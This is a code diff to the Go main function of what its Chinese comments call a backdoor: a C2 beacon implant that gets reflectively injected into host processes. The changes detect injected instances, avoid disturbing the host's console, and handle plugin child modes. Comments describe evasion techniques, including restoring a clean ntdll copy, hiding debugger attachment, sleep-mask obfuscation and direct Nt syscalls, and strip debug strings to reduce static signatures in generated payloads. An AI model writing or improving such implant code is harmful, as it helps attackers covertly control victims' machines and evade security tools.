@@ -42,18 +42,36 @@ const (
 )
 
 func main() {
+	// 反射/注入实例判定必须早于 hideConsoleWindow：注入实例跑在宿主进程里，
+	// 控制台属于宿主。判定结果同时决定内部模式是否可信（宿主 argv 不可信）。
+	reflected := runningReflected()
+
+	// 内部模式（PE 插件子进程）的轻量预解析。必须在
+	// hideConsoleWindow / stealthStart / flag.Parse 之前完成：嵌入配置的载荷
+	// 绝不能把宿主 argv 交给 flag.Parse（未知参数会 os.Exit(2) 带走宿主）。
+	internal := resolveInternalMode(os.Args[1:], reflected)
+
 	// 无黑窗：默认构建是 GUI 子系统（-H=windowsgui），这里为空转；只有控制台
 	// 调试版才会命中并脱离控制台。放在最早期，避免窗口闪一下。
-	hideConsoleWindow()
+	//
+	// 反射/注入实例跳过：此时 GetConsoleWindow 返回的是宿主进程的控制台，
+	// FreeConsole 会把宿主控制台一起摘掉（对 cmd/powershell 等宿主是明显副作用）。
+	if !reflected {
+		hideConsoleWindow()
+	}
 
 	// 进程级隐蔽初始化尽量早做：恢复 ntdll 干净副本、隐藏调试器附加、安静化
 	// 控制台。失败只降级（见 stealthStart），不影响后门功能。
+	//
+	// 这里不按反射实例门控：睡眠混淆必须忽略 Ctrl+C（否则加密窗口里 Go 的信号
+	// 处理可能执行已加密的代码页），且注入实例同样依赖 Nt 直接调用层（0xB4/0xA3
+	// 的远程内存/线程原语）。已知副作用：宿主控制台的 Ctrl+C 会被忽略。
 	stealthStart()
 
 	// 子进程模式（PE 插件隔离执行）必须在装载配置之前分流：子进程只做事，
 	// 不连监听器、不读密钥文件。
 	childKind := flag.String("run-plugin", "", "内部使用：以子进程方式执行插件（pe）")
-	childEntry := flag.String("run-plugin-entry", "go", "内部使用：子进程执行的插件入口")
+	childEntry := flag.String("run-plugin-entry", defaultPluginEntry, "内部使用：子进程执行的插件入口")
 	configPath := flag.String("c", "./beacon.json", "配置文件路径")
 	flag.StringVar(configPath, "config", "./beacon.json", "配置文件路径（-c 的别名）")
 	listener := flag.String("listener", "", "覆盖监听器地址（host:port）")
@@ -62,11 +80,9 @@ func main() {
 	initOnly := flag.Bool("init", false, "只生成/补齐配置文件后退出")
 	once := flag.Bool("once", false, "领一条任务执行完就退出（自测用）")
 	maskTest := flag.Bool("mask-test", false, "内部测试：反复执行睡眠混淆并打印自检标记")
-	// 注入/克隆载荷（编译期已注入配置）会被反射加载进宿主进程内执行：此时
-	// 进程的命令行属于宿主（例如 cmd.exe /c ping ...），绝不能把它交给
-	// flag.Parse——遇到未知参数时 flag 包会直接 os.Exit(2)，把宿主进程带走。
-	// 这类载荷不需要命令行参数（配置全部编译期注入），跳过解析即可。
+
 	if embeddedConfigValue == "" {
+		// 手工/空配置构建：保持原有 CLI 行为（包括 -run-plugin / -mask-test）。
 		flag.Parse()
 		if *childKind != "" {
 			runPluginChild(*childKind, *childEntry)
@@ -74,6 +90,21 @@ func main() {
 		}
 		if *maskTest {
 			runSleepMaskSelfTest()
+			return
+		}
+	} else {
+		// 嵌入配置（注入/克隆/生成载荷）：跳过 flag.Parse，只响应预解析出的
+		// 内部模式（PE 插件子进程）；其余宿主 argv 一律忽略，配置全部来自编译期注入。
+		//
+		// 为什么不用 flag 变量：flag.Parse 遇到宿主 argv 里的未知参数会直接
+		// os.Exit(2)，把宿主进程带走；这里只认内部参数，其它一律当不存在。
+		//
+		// 为什么不在这里响应 -mask-test：那是排障自检，只在手工空配置构建里
+		// 使用（见 tools/maskscan/README.md）。若在嵌入配置分支引用自检入口，
+		// 链接器会把自检 marker 与 XT_MASK_* 调试串保留进所有生成载荷，增加
+		// 静态特征——保持 DCE 掉它们比多一个调试入口更重要。
+		if internal.PluginKind != "" {
+			runPluginChild(internal.PluginKind, internal.PluginEntry)
 			return
 		}
 	}
